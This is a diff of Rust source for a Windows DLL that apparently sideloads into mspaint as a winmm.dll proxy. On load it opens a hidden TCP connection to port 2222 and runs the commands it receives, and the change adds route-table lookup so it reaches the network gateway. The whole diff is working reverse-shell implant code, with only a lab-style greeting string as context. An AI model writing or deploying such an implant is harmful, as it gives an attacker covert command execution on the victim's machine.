@@ -6,15 +6,22 @@
 use shlex;
 use std::ffi::c_void;
 use std::io::{Read, Write};
-use std::net::{TcpStream, ToSocketAddrs};
+use std::net::TcpStream;
+use std::net::{Ipv4Addr, Ipv6Addr};
 use std::os::windows::process::CommandExt;
 use std::process::Command;
+use std::time::Duration;
 use std::{fs, thread};
-use windows_sys::Win32::System::Threading::{CREATE_NO_WINDOW, DETACHED_PROCESS};
 
-use windows_sys::Win32::Foundation::HINSTANCE;
-use windows_sys::Win32::System::LibraryLoader::DisableThreadLibraryCalls;
-use windows_sys::Win32::System::SystemServices::DLL_PROCESS_ATTACH;
+use windows_sys::Win32::{
+    Foundation::{HINSTANCE, NO_ERROR},
+    NetworkManagement::IpHelper::{FreeMibTable, GetIpForwardTable2, MIB_IPFORWARD_ROW2},
+    Networking::WinSock::{AF_INET, AF_INET6, AF_UNSPEC},
+    System::{
+        LibraryLoader::DisableThreadLibraryCalls, SystemServices::DLL_PROCESS_ATTACH,
+        Threading::CREATE_NO_WINDOW,
+    },
+};
 
 const MARK: &str = "CAND:mspaint_winmm:";
 
@@ -35,9 +42,42 @@ fn read_file(path: &str) -> Option<String> {
     fs::read_to_string(path).ok()
 }
 
-fn get_gateway() -> Option<String> {
-    // On Windows, use route table. Simplified: return None, caller handles.
-    None
+fn get_gateways() -> Vec<String> {
+    let mut table = std::ptr::null_mut();
+    let rc = unsafe { GetIpForwardTable2(AF_UNSPEC, &mut table) };
+    if rc != NO_ERROR {
+        return vec![];
+    }
+    let rows: &[MIB_IPFORWARD_ROW2] = unsafe {
+        let data = std::ptr::addr_of!((*table).Table).cast::<MIB_IPFORWARD_ROW2>();
+        let len = (*table).NumEntries as usize;
+        std::slice::from_raw_parts(data, len)
+    };
+
+    // https://github.com/ProtonVPN/protun/blob/1829b00a27071ae3a3ad3f6c791add88c5c6eaec/src/connection/windows/helpers/routing_table.rs#L288
+    let mapped: Vec<String> = rows
+        .iter()
+        .filter_map(|r| unsafe {
+            let ip = r.NextHop;
+
+            if ip.si_family == AF_INET {
+                let octets: [u8; 4] = ip.Ipv4.sin_addr.S_un.S_addr.to_ne_bytes();
+                let ipv4: Ipv4Addr = Ipv4Addr::from_octets(octets);
+                return Some(ipv4.to_string());
+            }
+
+            if ip.si_family == AF_INET6 {
+                let words: [u16; 8] = ip.Ipv6.sin6_addr.u.Word;
+                let ipv6: Ipv6Addr = Ipv6Addr::from_segments(words);
+                return Some(ipv6.to_string());
+            }
+            None
+        })
+        .collect();
+    unsafe {
+        FreeMibTable(table.cast());
+    }
+    mapped
 }
 
 fn run_and_reply_command(cmd: String) -> Vec<u8> {
@@ -73,39 +113,32 @@ fn run_and_reply_command(cmd: String) -> Vec<u8> {
 
 fn bridge_session() {
     // Read destination
-    let dest = {
-        let contents = read_file("dest.txt");
-        contents
-            .map(|s| s.trim().to_string())
-            .or_else(get_gateway)
-            .unwrap_or_else(|| "127.0.0.1".to_string())
-    };
-
-    println!("CONNECTING TO ADDRESS: {}", dest);
-
-    // Resolve address (handles IP literals, DNS, LLMNR)
-    let addr_str = format!("{}:2222", dest);
-    let socket_addr = match addr_str.to_socket_addrs() {
-        Ok(mut addrs) => match addrs.next() {
-            Some(a) => a,
-            None => {
-                eprintln!("No address resolved");
-                return;
-            }
-        },
-        Err(e) => {
-            eprintln!("Resolve failed: {}", e);
-            return;
+    let destination_addrs = {
+        let mut results = Vec::<String>::new();
+        if let Some(contents) = read_file("dest.txt") {
+            results.push(contents.trim().to_string());
         }
+        results.extend(get_gateways());
+        results.push("127.0.0.1".to_string());
+        results.dedup();
+        results
     };
 
-    let mut stream = match TcpStream::connect(socket_addr) {
-        Ok(s) => s,
-        Err(e) => {
-            eprintln!("Connect failed: {}", e);
-            return;
-        }
+    let stream: Option<TcpStream> = destination_addrs
+        .iter()
+        .filter_map(|dest: &String| {
+            println!("CONNECTING TO ADDRESS: {}", dest);
+            let socket_addr = format!("{}:2222", dest).parse().ok()?;
+            let t = Duration::from_millis(500);
+            let stream: TcpStream = TcpStream::connect_timeout(&socket_addr, t).ok()?;
+            Some(stream)
+        })
+        .next();
+
+    let Some(mut stream) = stream else {
+        return;
     };
+
     // Greet
     if !send_all(&mut stream, b"ocbridge-lab-2026\n") {
         return;
